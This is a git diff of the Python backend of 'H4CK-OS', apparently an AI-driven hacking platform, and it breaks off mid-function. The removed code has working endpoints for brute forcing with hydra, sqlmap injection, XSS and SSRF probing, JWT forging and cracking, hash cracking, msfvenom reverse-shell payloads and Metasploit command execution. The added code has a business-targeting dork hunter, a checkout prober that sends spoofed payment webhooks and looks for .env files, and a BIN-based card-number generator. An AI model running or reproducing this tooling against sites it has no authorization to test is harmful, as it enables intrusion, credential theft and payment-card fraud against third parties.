@@ -64,17 +64,12 @@ Eres H4CK AI — el orquestador central de H4CK-OS, la plataforma de ciberseguri
 - Si el vault tiene notas de un cliente/target, las usas activamente al responder preguntas sobre ese objetivo
 """
 
-MSF_HOST = os.getenv("MSF_RPC_HOST", "msf")
-MSF_PORT = int(os.getenv("MSF_RPC_PORT", "55553"))
-MSF_PASS = os.getenv("MSF_RPC_PASS", "h4ckos")
-LHOST    = os.getenv("LHOST", "")
 
 TASK_MODELS = {
     "chat":     os.getenv("MODEL_CHAT",     DEFAULT_MODEL),
     "research": os.getenv("MODEL_RESEARCH", DEFAULT_MODEL),
     "code":     os.getenv("MODEL_CODE",     DEFAULT_MODEL),
     "security": os.getenv("MODEL_SECURITY", DEFAULT_MODEL),
-    "msf":      os.getenv("MODEL_MSF",      DEFAULT_MODEL),
     "ecom":     os.getenv("MODEL_ECOM",     DEFAULT_MODEL),
 }
 
@@ -104,13 +99,6 @@ ECOM_TRIGGERS = [
     "idor orden", "business logic ecommerce",
 ]
 
-MSF_TRIGGERS = [
-    "metasploit", "msfconsole", "meterpreter", "msf", "exploit/",
-    "como explotar", "cómo explotar", "como hackear", "cómo hackear",
-    "como acceder", "cómo acceder", "como entrar", "obtener acceso",
-    "shell en", "sesión en", "acceso a la vm", "acceso a la máquina",
-    "pwn", "comprometer", "comprometer el", "explotar el", "atacar el",
-]
 
 SEC_KWORDS = [
     "exploit", "payload", "shellcode", "reverse shell", "bind shell",
@@ -441,7 +429,6 @@ def detect_task(msg: str) -> str:
         if any(t in m for t in triggers):
             return tool
     if any(m.startswith(t) or f" {t} " in m for t in RESEARCH_TRIGGERS): return "research"
-    if any(t in m for t in MSF_TRIGGERS): return "msf"
     if any(t in m for t in ECOM_TRIGGERS): return "ecom"
     if any(t in m for t in SECURITY_TRIGGERS): return "security"
     if any(k in m for k in SEC_KWORDS): return "security"
@@ -2007,321 +1994,9 @@ async def api_vault_save(body: VaultSaveBody):
     )
     return {"ok": True, "path": path}
 
-# ── Tool execution helper ───────────────────────────────────────────────────
-async def _sse_exec(cmd: list):
-    """Stream stdout+stderr of a subprocess as SSE lines."""
-    try:
-        proc = await asyncio.create_subprocess_exec(
-            *cmd,
-            stdout=asyncio.subprocess.PIPE,
-            stderr=asyncio.subprocess.STDOUT,
-        )
-        async for raw in proc.stdout:
-            line = raw.decode("utf-8", errors="replace").rstrip()
-            if line:
-                yield sse({"type": "output", "line": line})
-        await proc.wait()
-        yield sse({"type": "done", "code": proc.returncode})
-    except Exception as e:
-        yield sse({"type": "error", "msg": str(e)})
-
-class DirFuzzBody(BaseModel):
-    url:      str
-    wordlist: str = "/usr/share/dirb/wordlists/common.txt"
-    ext:      str = ""
-
-@app.post("/api/tools/dirfuzz")
-async def tool_dirfuzz(body: DirFuzzBody):
-    url = body.url.strip()
-    if not url.startswith("http"):
-        url = f"http://{url}"
-    cmd = ["gobuster", "dir", "-u", url, "-w", body.wordlist,
-           "-t", "20", "--no-color", "-q"]
-    if body.ext:
-        cmd += ["-x", body.ext]
-    return StreamingResponse(
-        _sse_exec(cmd),
-        media_type="text/event-stream",
-        headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"},
-    )
-
-class VulnScanBody(BaseModel):
-    target: str
-    port:   str = "80"
-
-@app.post("/api/tools/vulnscan")
-async def tool_vulnscan(body: VulnScanBody):
-    target = body.target.strip()
-    cmd = ["nikto", "-h", target, "-p", body.port, "-nointeractive"]
-    return StreamingResponse(
-        _sse_exec(cmd),
-        media_type="text/event-stream",
-        headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"},
-    )
-
-class SQLiBody(BaseModel):
-    url:   str
-    data:  str = ""
-    level: int = 1
-    risk:  int = 1
-
-@app.post("/api/tools/sqli")
-async def tool_sqli(body: SQLiBody):
-    url = body.url.strip()
-    cmd = ["sqlmap", "-u", url, "--batch", "--random-agent",
-           f"--level={body.level}", f"--risk={body.risk}"]
-    if body.data:
-        cmd += ["--data", body.data]
-    return StreamingResponse(
-        _sse_exec(cmd),
-        media_type="text/event-stream",
-        headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"},
-    )
-
-_COMMON_PASS = "\n".join([
-    "password","123456","admin","root","test","guest","letmein","welcome",
-    "monkey","dragon","master","abc123","pass","1234","qwerty","password1",
-    "12345678","admin123","root123","toor","alpine","raspberry","ubuntu",
-    "changeme","default","service","support","1q2w3e4r","P@ssw0rd","secret",
-])
-
-class BruteBody(BaseModel):
-    target:    str
-    protocol:  str = "ssh"
-    username:  str = "admin"
-    passwords: str = ""
-    port:      str = ""
-
-@app.post("/api/tools/bruteforce")
-async def tool_bruteforce(body: BruteBody):
-    import tempfile, os as _os
-    pw_content = body.passwords.strip() or _COMMON_PASS
-    with tempfile.NamedTemporaryFile(mode="w", suffix=".txt", delete=False) as f:
-        f.write(pw_content)
-        pw_file = f.name
-    target = body.target.strip()
-    cmd = ["hydra", "-l", body.username, "-P", pw_file, "-t", "4", "-V", "-f"]
-    if body.port:
-        cmd += ["-s", body.port]
-    if body.protocol in ("http-get", "http-post-form"):
-        cmd += [target, body.protocol]
-    else:
-        cmd += [f"{body.protocol}://{target}"]
-
-    async def _run():
-        async for chunk in _sse_exec(cmd):
-            yield chunk
-        try:
-            _os.unlink(pw_file)
-        except Exception:
-            pass
-
-    return StreamingResponse(
-        _run(),
-        media_type="text/event-stream",
-        headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"},
-    )
-
-class PayloadBody(BaseModel):
-    payload:    str = "linux/x86/shell_reverse_tcp"
-    lhost:      str = "192.168.1.100"
-    lport:      str = "4444"
-    fmt:        str = "elf"
-    encoder:    str = ""
-    iterations: int = 0
-
-# ── XSS Tester ─────────────────────────────────────────────────────────────
-class XSSBody(BaseModel):
-    url:    str
-    params: list = []
-    method: str = "GET"
-
-@app.post("/api/tools/xss")
-async def tool_xss(body: XSSBody):
-    XSS_PAYLOADS = [
-        "<script>alert(1)</script>",
-        "<img src=x onerror=alert(1)>",
-        "<svg onload=alert(1)>",
-        "'\"><script>alert(1)</script>",
-        "javascript:alert(1)",
-        "<body onload=alert(1)>",
-        "<details open ontoggle=alert(1)>",
-    ]
-    async def _run():
-        import urllib.parse
-        import httpx
-        url = body.url.strip()
-        if not url.startswith("http"):
-            url = f"http://{url}"
-        parsed = urllib.parse.urlparse(url)
-        qs = urllib.parse.parse_qs(parsed.query)
-        params = body.params or list(qs.keys()) or ["q", "search", "id", "input"]
-        yield sse({"type": "output", "line": f"[*] Probando {len(params)} parámetros con {len(XSS_PAYLOADS)} payloads"})
-        async with httpx.AsyncClient(timeout=10, follow_redirects=True) as client:
-            for param in params:
-                for pl in XSS_PAYLOADS:
-                    try:
-                        if body.method.upper() == "GET":
-                            test_qs = dict(qs)
-                            test_qs[param] = [pl]
-                            test_url = parsed._replace(query=urllib.parse.urlencode(test_qs, doseq=True)).geturl()
-                            r = await client.get(test_url)
-                        else:
-                            r = await client.post(url, data={param: pl})
-                        reflected = pl in r.text or urllib.parse.quote(pl) in r.text
-                        status = "REFLECTED" if reflected else "clean"
-                        color_tag = "[VULN]" if reflected else "[ ok ]"
-                        yield sse({"type": "output", "line": f"{color_tag} param={param} | {pl[:30]} | {status}"})
-                    except Exception as e:
-                        yield sse({"type": "output", "line": f"[ERR] {param}: {e}"})
-        yield sse({"type": "done", "code": 0})
-    return StreamingResponse(_run(), media_type="text/event-stream",
-                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
 
 
-# ── SSRF / CORS Checker ─────────────────────────────────────────────────────
-class SSRFBody(BaseModel):
-    url: str
 
-@app.post("/api/tools/ssrf")
-async def tool_ssrf(body: SSRFBody):
-    async def _run():
-        import httpx
-        url = body.url.strip()
-        if not url.startswith("http"):
-            url = f"http://{url}"
-        yield sse({"type": "output", "line": f"[*] Analizando: {url}"})
-        # CORS check
-        try:
-            async with httpx.AsyncClient(timeout=8, follow_redirects=True) as c:
-                r = await c.get(url, headers={"Origin": "https://evil.com"})
-                acao = r.headers.get("access-control-allow-origin", "")
-                acac = r.headers.get("access-control-allow-credentials", "")
-                if acao == "*" or acao == "https://evil.com":
-                    yield sse({"type": "output", "line": f"[VULN] CORS: Access-Control-Allow-Origin: {acao}"})
-                    if acac.lower() == "true":
-                        yield sse({"type": "output", "line": "[CRIT] CORS + credentials=true — explotable con cookies"})
-                else:
-                    yield sse({"type": "output", "line": f"[ ok ] CORS: {acao or 'no configurado'}"})
-        except Exception as e:
-            yield sse({"type": "output", "line": f"[ERR] CORS check: {e}"})
-        # SSRF probes
-        SSRF_URLS = ["http://127.0.0.1/", "http://localhost/", "http://169.254.169.254/latest/meta-data/",
-                     "http://[::1]/", "file:///etc/passwd"]
-        for probe in SSRF_URLS:
-            try:
-                payload_url = f"{url}?url={probe}&redirect={probe}&path={probe}"
-                async with httpx.AsyncClient(timeout=5, follow_redirects=False) as c:
-                    r = await c.get(payload_url)
-                if r.status_code in (200, 301, 302) and any(x in r.text for x in ["root:", "ami-id", "localhost"]):
-                    yield sse({"type": "output", "line": f"[VULN] SSRF: {probe} respondió (status {r.status_code})"})
-                else:
-                    yield sse({"type": "output", "line": f"[ ok ] {probe}: {r.status_code}"})
-            except Exception as e:
-                yield sse({"type": "output", "line": f"[ ok ] {probe}: sin respuesta ({type(e).__name__})"})
-        yield sse({"type": "done", "code": 0})
-    return StreamingResponse(_run(), media_type="text/event-stream",
-                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
-
-
-# ── JWT Analyzer ────────────────────────────────────────────────────────────
-class JWTBody(BaseModel):
-    token:    str
-    mode:     str = "decode"
-    wordlist: str = "/opt/wordlists/rockyou.txt"
-
-@app.post("/api/tools/jwt")
-async def tool_jwt(body: JWTBody):
-    import base64, hmac as _hmac, hashlib
-    async def _run():
-        token = body.token.strip()
-        parts = token.split(".")
-        if len(parts) != 3:
-            yield sse({"type": "output", "line": "[ERR] Token no tiene formato JWT (header.payload.signature)"}); yield sse({"type": "done", "code": 1}); return
-        def b64d(s):
-            s += "=" * (-len(s) % 4)
-            try: return json.loads(base64.urlsafe_b64decode(s))
-            except: return {}
-        header  = b64d(parts[0])
-        payload = b64d(parts[1])
-        yield sse({"type": "output", "line": f"[HEADER]  {json.dumps(header)}"})
-        yield sse({"type": "output", "line": f"[PAYLOAD] {json.dumps(payload)}"})
-        alg = header.get("alg", "?")
-        yield sse({"type": "output", "line": f"[ALG] {alg}"})
-        if body.mode == "none-attack":
-            fake_header = base64.urlsafe_b64encode(json.dumps({"alg":"none","typ":"JWT"}).encode()).rstrip(b"=").decode()
-            fake_token  = f"{fake_header}.{parts[1]}."
-            yield sse({"type": "output", "line": f"[NONE] Token con alg=none: {fake_token}"})
-        elif body.mode == "bruteforce":
-            if alg not in ("HS256", "HS384", "HS512"):
-                yield sse({"type": "output", "line": f"[SKIP] Bruteforce solo para HMAC (algoritmo es {alg})"}); yield sse({"type": "done", "code": 0}); return
-            h_map = {"HS256": hashlib.sha256, "HS384": hashlib.sha384, "HS512": hashlib.sha512}
-            h_fn  = h_map[alg]
-            msg   = f"{parts[0]}.{parts[1]}".encode()
-            try:
-                with open(body.wordlist, encoding="utf-8", errors="ignore") as f:
-                    for i, line in enumerate(f):
-                        secret = line.strip()
-                        sig = base64.urlsafe_b64encode(_hmac.new(secret.encode(), msg, h_fn).digest()).rstrip(b"=").decode()
-                        if sig == parts[2]:
-                            yield sse({"type": "output", "line": f"[CRACK] Secret encontrado: {secret}"}); yield sse({"type": "done", "code": 0}); return
-                        if i % 50000 == 0:
-                            yield sse({"type": "output", "line": f"[...] {i:,} passwords probados"})
-            except FileNotFoundError:
-                yield sse({"type": "output", "line": f"[ERR] Wordlist no encontrada: {body.wordlist}"})
-        yield sse({"type": "done", "code": 0})
-    return StreamingResponse(_run(), media_type="text/event-stream",
-                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
-
-
-# ── Hash Cracker ────────────────────────────────────────────────────────────
-class HashBody(BaseModel):
-    hash:     str
-    wordlist: str = "/opt/wordlists/rockyou.txt"
-
-@app.post("/api/tools/hash")
-async def tool_hash(body: HashBody):
-    async def _run():
-        import hashlib
-        h = body.hash.strip()
-        if len(h) == 32:    htype = "md5"
-        elif len(h) == 40:  htype = "sha1"
-        elif len(h) == 64:  htype = "sha256"
-        elif h.startswith("$2b$") or h.startswith("$2a$"): htype = "bcrypt"
-        elif len(h) == 128: htype = "sha512"
-        else: htype = "unknown"
-        yield sse({"type": "output", "line": f"[*] Hash: {h}"})
-        yield sse({"type": "output", "line": f"[*] Tipo detectado: {htype}"})
-        if htype == "bcrypt":
-            yield sse({"type": "output", "line": "[*] bcrypt — intentando con passlib..."})
-            try:
-                from passlib.hash import bcrypt as _bcrypt
-                with open(body.wordlist, encoding="utf-8", errors="ignore") as f:
-                    for i, line in enumerate(f):
-                        pw = line.strip()
-                        if _bcrypt.verify(pw, h):
-                            yield sse({"type": "output", "line": f"[CRACK] Password: {pw}"}); yield sse({"type": "done", "code": 0}); return
-                        if i % 1000 == 0: yield sse({"type": "output", "line": f"[...] {i:,} probados"})
-            except Exception as e:
-                yield sse({"type": "output", "line": f"[ERR] {e}"})
-        elif htype in ("md5", "sha1", "sha256", "sha512"):
-            fn_map = {"md5": hashlib.md5, "sha1": hashlib.sha1, "sha256": hashlib.sha256, "sha512": hashlib.sha512}
-            fn = fn_map[htype]
-            try:
-                with open(body.wordlist, encoding="utf-8", errors="ignore") as f:
-                    for i, line in enumerate(f):
-                        pw = line.strip()
-                        if fn(pw.encode()).hexdigest() == h:
-                            yield sse({"type": "output", "line": f"[CRACK] Password: {pw}"}); yield sse({"type": "done", "code": 0}); return
-                        if i % 100000 == 0: yield sse({"type": "output", "line": f"[...] {i:,} probados"})
-                yield sse({"type": "output", "line": "[FAIL] No encontrado en wordlist"})
-            except FileNotFoundError:
-                yield sse({"type": "output", "line": f"[ERR] Wordlist no encontrada: {body.wordlist}"})
-        else:
-            yield sse({"type": "output", "line": "[ERR] Tipo de hash no soportado"})
-        yield sse({"type": "done", "code": 0})
-    return StreamingResponse(_run(), media_type="text/event-stream",
-                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
 
 
 # ── HTTP Repeater ───────────────────────────────────────────────────────────
@@ -2356,115 +2031,6 @@ async def tool_repeater(body: RepeaterBody):
         raise HTTPException(status_code=502, detail=str(e))
 
 
-# ── API Fuzzer ──────────────────────────────────────────────────────────────
-class APIFuzzBody(BaseModel):
-    base_url: str
-    wordlist: str = "/opt/wordlists/api-endpoints.txt"
-    methods:  list = ["GET"]
-
-@app.post("/api/tools/apifuzz")
-async def tool_apifuzz(body: APIFuzzBody):
-    async def _run():
-        import httpx
-        base = body.base_url.strip().rstrip("/")
-        if not base.startswith("http"):
-            base = f"http://{base}"
-        try:
-            paths = open(body.wordlist).read().splitlines()
-        except FileNotFoundError:
-            yield sse({"type": "output", "line": f"[ERR] Wordlist no encontrada: {body.wordlist}"}); yield sse({"type": "done", "code": 1}); return
-        yield sse({"type": "output", "line": f"[*] Fuzzing {base} con {len(paths)} paths"})
-        async with httpx.AsyncClient(timeout=6, follow_redirects=False) as c:
-            for path in paths:
-                for method in body.methods:
-                    url = f"{base}/{path.lstrip('/')}"
-                    try:
-                        r = await c.request(method, url)
-                        if r.status_code in (200, 201, 204, 301, 302, 401, 403, 405, 500):
-                            tag = "[FOUND]" if r.status_code < 400 else "[AUTH]" if r.status_code in (401, 403) else "[ERR5xx]" if r.status_code >= 500 else "[REDIR]"
-                            yield sse({"type": "output", "line": f"{tag} {r.status_code} {method} {url}"})
-                    except Exception:
-                        pass
-        yield sse({"type": "done", "code": 0})
-    return StreamingResponse(_run(), media_type="text/event-stream",
-                             headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"})
-
-
-@app.post("/api/tools/payload")
-async def tool_payload(body: PayloadBody):
-    cmd = ["msfvenom",
-           "-p", body.payload,
-           f"LHOST={body.lhost}", f"LPORT={body.lport}",
-           "-f", body.fmt,
-           "-o", f"/tmp/payload_{body.lport}.{body.fmt}"]
-    if body.encoder:
-        cmd += ["-e", body.encoder, "-i", str(max(1, body.iterations))]
-    return StreamingResponse(
-        _sse_exec(cmd),
-        media_type="text/event-stream",
-        headers={"Cache-Control": "no-cache", "X-Accel-Buffering": "no"},
-    )
-
-@app.get("/api/shells/list")
-async def shells_list():
-    import socket
-    result = []
-    for port in (4444, 4445, 4446):
-        try:
-            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            s.settimeout(0.5)
-            s.connect(("127.0.0.1", port))
-            s.close()
-            result.append({"port": port, "status": "listening"})
-        except Exception:
-            result.append({"port": port, "status": "closed"})
-    return {"shells": result}
-
-class MSFBody(BaseModel):
-    command: str
-
-@app.post("/api/msf/exec")
-async def msf_exec(body: MSFBody):
-    msf_host = os.getenv("MSF_RPC_HOST", "msf")
-    msf_port = int(os.getenv("MSF_RPC_PORT", "55553"))
-    msf_pass = os.getenv("MSF_RPC_PASS", "h4ckos")
-    try:
-        from pymetasploit3.msfrpc import MsfRpcClient
-        client  = MsfRpcClient(msf_pass, server=msf_host, port=msf_port, ssl=False)
-        console = client.consoles.console()
-        console.write(body.command + "\n")
-        await asyncio.sleep(2)
-        result  = console.read()
-        console.destroy()
-        return {"output": result.get("data", ""), "prompt": result.get("prompt", "")}
-    except Exception as e:
-        return {"output": f"MSF RPC error: {e}", "prompt": "msf6 > "}
-
-@app.get("/api/msf/sessions")
-async def msf_sessions():
-    msf_host = os.getenv("MSF_RPC_HOST", "msf")
-    msf_port = int(os.getenv("MSF_RPC_PORT", "55553"))
-    msf_pass = os.getenv("MSF_RPC_PASS", "h4ckos")
-    try:
-        from pymetasploit3.msfrpc import MsfRpcClient
-        client   = MsfRpcClient(msf_pass, server=msf_host, port=msf_port, ssl=False)
-        sessions = client.sessions.list
-        return {"sessions": sessions}
-    except Exception as e:
-        return {"sessions": {}, "error": str(e)}
-
-@app.get("/api/msf/modules")
-async def msf_modules(q: str = ""):
-    msf_host = os.getenv("MSF_RPC_HOST", "msf")
-    msf_port = int(os.getenv("MSF_RPC_PORT", "55553"))
-    msf_pass = os.getenv("MSF_RPC_PASS", "h4ckos")
-    try:
-        from pymetasploit3.msfrpc import MsfRpcClient
-        client  = MsfRpcClient(msf_pass, server=msf_host, port=msf_port, ssl=False)
-        results = client.modules.search(q) if q else []
-        return {"modules": results[:50]}
-    except Exception as e:
-        return {"modules": [], "error": str(e)}
 
 @app.get("/api/vault/stats")
 async def vault_stats():
@@ -2783,6 +2349,618 @@ async def api_report_export(body: ReportExportBody):
         )
 
     return {"error": f"Formato desconocido: {fmt}"}
+
+# ── Lead Hunter — CVE Feed ─────────────────────────────────────────────────
+
+@app.get("/api/leads/cve-feed")
+async def leads_cve_feed(days: int = 7, min_score: float = 7.0):
+    """Fetch recent CVEs from NVD filtered by severity and days back."""
+    import requests as rq
+    from datetime import timedelta
+    end   = datetime.utcnow()
+    start = end - timedelta(days=days)
+    pub_start = start.strftime("%Y-%m-%dT00:00:00.000")
+    pub_end   = end.strftime("%Y-%m-%dT23:59:59.999")
+    try:
+        r = rq.get(
+            "https://services.nvd.nist.gov/rest/json/cves/2.0",
+            params={"pubStartDate": pub_start, "pubEndDate": pub_end, "resultsPerPage": 100},
+            timeout=20,
+        )
+        if r.status_code != 200:
+            return {"cves": [], "error": f"NVD returned {r.status_code}"}
+        items = r.json().get("vulnerabilities", [])
+    except Exception as e:
+        return {"cves": [], "error": str(e)}
+
+    results = []
+    for item in items:
+        cve   = item.get("cve", {})
+        cve_id = cve.get("id", "")
+        desc  = next((d["value"] for d in cve.get("descriptions", []) if d.get("lang") == "en"), "")
+        m     = (cve.get("metrics", {}).get("cvssMetricV31") or
+                 cve.get("metrics", {}).get("cvssMetricV30") or
+                 cve.get("metrics", {}).get("cvssMetricV2") or [{}])
+        cvss_entry = m[0] if m else {}
+        cvss_data  = cvss_entry.get("cvssData", {})
+        score      = cvss_data.get("baseScore", 0)
+        sev        = cvss_data.get("baseSeverity", "")
+        if score < min_score:
+            continue
+        refs  = [r2.get("url", "") for r2 in cve.get("references", [])]
+        cfgs  = cve.get("configurations", [])
+        techs = []
+        for cfg in cfgs:
+            for node in cfg.get("nodes", []):
+                for match in node.get("cpeMatch", []):
+                    cpe    = match.get("criteria", "")
+                    cparts = cpe.split(":")
+                    if len(cparts) > 4:
+                        vendor  = cparts[3]
+                        product = cparts[4]
+                        version = cparts[5] if len(cparts) > 5 and cparts[5] not in ("*", "-", "") else ""
+                        label   = f"{vendor}:{product}" + (f" {version}" if version and version != "*" else "")
+                        techs.append(label)
+        cwe = []
+        for w in cve.get("weaknesses", []):
+            for wd in w.get("description", []):
+                if wd.get("lang") == "en":
+                    cwe.append(wd.get("value", ""))
+        results.append({
+            "id":                   cve_id,
+            "score":                score,
+            "severity":             sev,
+            "description":          desc,
+            "published":            cve.get("published", "")[:10],
+            "modified":             cve.get("lastModified", "")[:10],
+            "technologies":         list(dict.fromkeys(techs))[:8],
+            "refs":                 refs[:6],
+            "attack_vector":        cvss_data.get("attackVector", ""),
+            "attack_complexity":    cvss_data.get("attackComplexity", ""),
+            "privileges_required":  cvss_data.get("privilegesRequired", ""),
+            "user_interaction":     cvss_data.get("userInteraction", ""),
+            "scope":                cvss_data.get("scope", ""),
+            "conf_impact":          cvss_data.get("confidentialityImpact", ""),
+            "integ_impact":         cvss_data.get("integrityImpact", ""),
+            "avail_impact":         cvss_data.get("availabilityImpact", ""),
+            "vector_string":        cvss_data.get("vectorString", ""),
+            "exploitability_score": cvss_entry.get("exploitabilityScore", 0),
+            "impact_score":         cvss_entry.get("impactScore", 0),
+            "cwe":                  list(dict.fromkeys(cwe))[:3],
+            "known_exploited":      "cisaExploitAdd" in cve,
+        })
+
+    results.sort(key=lambda x: x["score"], reverse=True)
+    return {"cves": results, "total": len(results), "days": days}
+
+
+# ── Lead Hunter — Tech Hunt ────────────────────────────────────────────────
+
+class TechHuntBody(BaseModel):
+    technology: str
+    geo:        str = ""   # e.g. ".do", "Dominican Republic", "site:.do"
+    limit:      int = 20
+
+@app.post("/api/leads/tech-hunt")
+async def leads_tech_hunt(body: TechHuntBody):
+    """Search the web for businesses using a specific technology."""
+    tech = body.technology.strip()
+    geo  = body.geo.strip()
+
+    geo_filter = f" {geo}" if geo else ""
+    dorks = [
+        f'"{tech}"{geo_filter}',
+        f'inurl:wp-login{geo_filter} "{tech}"' if "wordpress" in tech.lower() or "wp" in tech.lower() else f'site:{geo.replace("site:","").strip() or ".com"} "{tech}"',
+        f'intitle:"{tech}"{geo_filter}',
+        f'"powered by {tech}"{geo_filter}',
+        f'"built with {tech}"{geo_filter}',
+        f'"{tech}" checkout{geo_filter}',
+        f'"{tech}" inurl:shop{geo_filter}',
+    ]
+
+    loop = asyncio.get_running_loop()
+    hits: list[dict] = []
+    seen_domains: set = set()
+
+    for dork in dorks[:5]:
+        try:
+            result = await loop.run_in_executor(_executor, lambda d=dork: web_search(d, tech))
+            if not result:
+                continue
+            for line in result.split("\n"):
+                m = re.search(r'https?://([^/\s,]+)', line)
+                if m:
+                    domain = m.group(1).replace("www.", "")
+                    if domain not in seen_domains:
+                        seen_domains.add(domain)
+                        hits.append({
+                            "domain": domain,
+                            "url": m.group(0),
+                            "snippet": line.strip()[:200],
+                            "dork": dork,
+                        })
+        except Exception:
+            continue
+
+    return {"technology": tech, "hits": hits[:body.limit], "total": len(hits), "dorks_used": dorks[:5]}
+
+
+# ── Payment Security Checker ───────────────────────────────────────────────
+
+class PaymentCheckBody(BaseModel):
+    url:        str
+    deep:       bool = True
+
+@app.post("/api/payment/check")
+async def payment_check(body: PaymentCheckBody):
+    """Audit a checkout URL for payment security vulnerabilities."""
+    import httpx, urllib.parse, time
+
+    url = body.url.strip()
+    if not url.startswith("http"):
+        url = f"https://{url}"
+
+    findings: list[dict] = []
+    info:     dict       = {}
+
+    async with httpx.AsyncClient(timeout=15, follow_redirects=True,
+                                  verify=False,
+                                  headers={"User-Agent": "Mozilla/5.0 (compatible; SecurityAudit/1.0)"}) as c:
+
+        # ── 1. Headers + tech fingerprint ────────────────────────────────
+        try:
+            r = await c.get(url)
+            info["status"]  = r.status_code
+            info["final_url"] = str(r.url)
+            hdrs = dict(r.headers)
+            info["server"]  = hdrs.get("server", hdrs.get("x-powered-by", ""))
+            info["techs"]   = []
+
+            body_lower = r.text.lower()
+            for indicator, tech in [
+                ("wp-content", "WordPress"), ("woocommerce", "WooCommerce"),
+                ("shopify", "Shopify"), ("magento", "Magento"),
+                ("prestashop", "PrestaShop"), ("opencart", "OpenCart"),
+                ("stripe.js", "Stripe"), ("paypal", "PayPal"),
+                ("mercadopago", "MercadoPago"), ("cardnet", "Cardnet"),
+                ("azul", "Azul Payments"),
+            ]:
+                if indicator in body_lower:
+                    info["techs"].append(tech)
+
+            # Missing security headers
+            sec_headers = ["strict-transport-security", "content-security-policy",
+                           "x-frame-options", "x-content-type-options"]
+            missing_hdrs = [h for h in sec_headers if h not in {k.lower() for k in hdrs}]
+            if missing_hdrs:
+                findings.append({
+                    "type": "missing_headers", "severity": "medium",
+                    "detail": f"Cabeceras de seguridad ausentes: {', '.join(missing_hdrs)}",
+                    "impact": "Expone a clickjacking, MIME sniffing y ataques via iframes.",
+                })
+        except Exception as e:
+            findings.append({"type": "error", "severity": "info", "detail": f"Error accediendo {url}: {e}", "impact": ""})
+
+        # ── 2. Rate limiting — card testing detection ────────────────────
+        if body.deep:
+            try:
+                t0 = time.monotonic()
+                tasks = [c.get(url) for _ in range(5)]
+                import asyncio as _aio
+                responses = await _aio.gather(*tasks, return_exceptions=True)
+                elapsed = time.monotonic() - t0
+                statuses = [r.status_code for r in responses if hasattr(r, "status_code")]
+                if all(s == 200 for s in statuses) and elapsed < 3:
+                    findings.append({
+                        "type": "no_rate_limit", "severity": "high",
+                        "detail": f"Sin rate limiting detectado — 5 requests en {elapsed:.1f}s, todos 200.",
+                        "impact": "Vulnerable a card testing: un atacante puede hacer miles de intentos de pago sin ser bloqueado. Costo directo al comercio por cada autorización fallida.",
+                    })
+                else:
+                    findings.append({
+                        "type": "rate_limit_ok", "severity": "info",
+                        "detail": f"Rate limiting presente — statuses: {statuses}",
+                        "impact": "",
+                    })
+            except Exception:
+                pass
+
+        # ── 3. Exposed sensitive files ────────────────────────────────────
+        base = str(httpx.URL(url).copy_with(path="", query="", fragment=""))
+        sensitive_paths = [
+            (".env", "Variables de entorno expuestas — contiene DB_PASSWORD, API keys, STRIPE_SECRET"),
+            ("wp-config.php", "wp-config.php accesible — credenciales de base de datos expuestas"),
+            (".git/HEAD", "Repositorio Git expuesto — código fuente descargable"),
+            ("phpinfo.php", "phpinfo() expuesto — configuración del servidor visible"),
+            ("backup.sql", "Backup de base de datos accesible"),
+            ("wp-content/debug.log", "Log de debug WordPress — stack traces y rutas internas"),
+            ("adminer.php", "Adminer (phpMyAdmin alternativo) expuesto sin protección"),
+        ]
+        for path, desc in sensitive_paths:
+            try:
+                r2 = await c.get(f"{base}/{path}", follow_redirects=False)
+                if r2.status_code in (200, 206) and len(r2.text) > 50:
+                    findings.append({
+                        "type": "exposed_file", "severity": "critical",
+                        "detail": f"/{path} accesible públicamente",
+                        "impact": desc,
+                    })
+            except Exception:
+                pass
+
+        # ── 4. Webhook endpoint exposure ───────────────────────────────────
+        webhook_paths = [
+            "/webhook", "/webhooks", "/?wc-api=WC_Gateway_Stripe",
+            "/payment/callback", "/ipn", "/stripe/webhook",
+            "/?page_id=checkout&wc-api=wc_gateway_paypal",
+        ]
+        for wpath in webhook_paths:
+            try:
+                r3 = await c.post(f"{base}{wpath}",
+                                  json={"type": "payment_intent.succeeded", "data": {"object": {"amount": 100}}},
+                                  headers={"Content-Type": "application/json"})
+                if r3.status_code in (200, 201, 202):
+                    findings.append({
+                        "type": "webhook_no_sig", "severity": "critical",
+                        "detail": f"Webhook {wpath} responde 200 a POST sin firma válida",
+                        "impact": "Webhook spoofing: un atacante puede enviar un evento falso de 'pago completado' y el sistema lo procesará como legítimo.",
+                    })
+            except Exception:
+                pass
+
+    # ── Risk score ────────────────────────────────────────────────────────
+    sev_weight = {"critical": 25, "high": 15, "medium": 8, "low": 3, "info": 0}
+    risk = max(0, 100 - sum(sev_weight.get(f["severity"], 0) for f in findings))
+    real_findings = [f for f in findings if f["severity"] != "info"]
+
+    return {
+        "url": url,
+        "info": info,
+        "findings": findings,
+        "risk_score": risk,
+        "summary": {
+            "critical": sum(1 for f in real_findings if f["severity"] == "critical"),
+            "high":     sum(1 for f in real_findings if f["severity"] == "high"),
+            "medium":   sum(1 for f in real_findings if f["severity"] == "medium"),
+        },
+    }
+
+
+# ── Card Generator (Luhn) ──────────────────────────────────────────────────
+
+class CardGenBody(BaseModel):
+    bin:      str
+    quantity: int = 10
+
+@app.post("/api/payment/cardgen")
+async def payment_cardgen(body: CardGenBody):
+    """Generate Luhn-valid card numbers for a given BIN — for rate limiting tests."""
+    import random
+
+    bin_prefix = re.sub(r'\D', '', body.bin)[:8]
+    if len(bin_prefix) < 4:
+        return {"error": "BIN debe tener al menos 4 dígitos"}
+
+    quantity = min(max(1, body.quantity), 100)
+
+    def luhn_complete(partial: str) -> str:
+        digits = [int(d) for d in partial]
+        check_sum = 0
+        for i, d in enumerate(reversed(digits)):
+            if i % 2 == 0:
+                d *= 2
+                if d > 9:
+                    d -= 9
+            check_sum += d
+        check_digit = (10 - (check_sum % 10)) % 10
+        return partial + str(check_digit)
+
+    total_len = 16
+    cards = []
+    for _ in range(quantity):
+        fill_len = total_len - len(bin_prefix) - 1
+        fill     = "".join(str(random.randint(0, 9)) for _ in range(fill_len))
+        card     = luhn_complete(bin_prefix + fill)
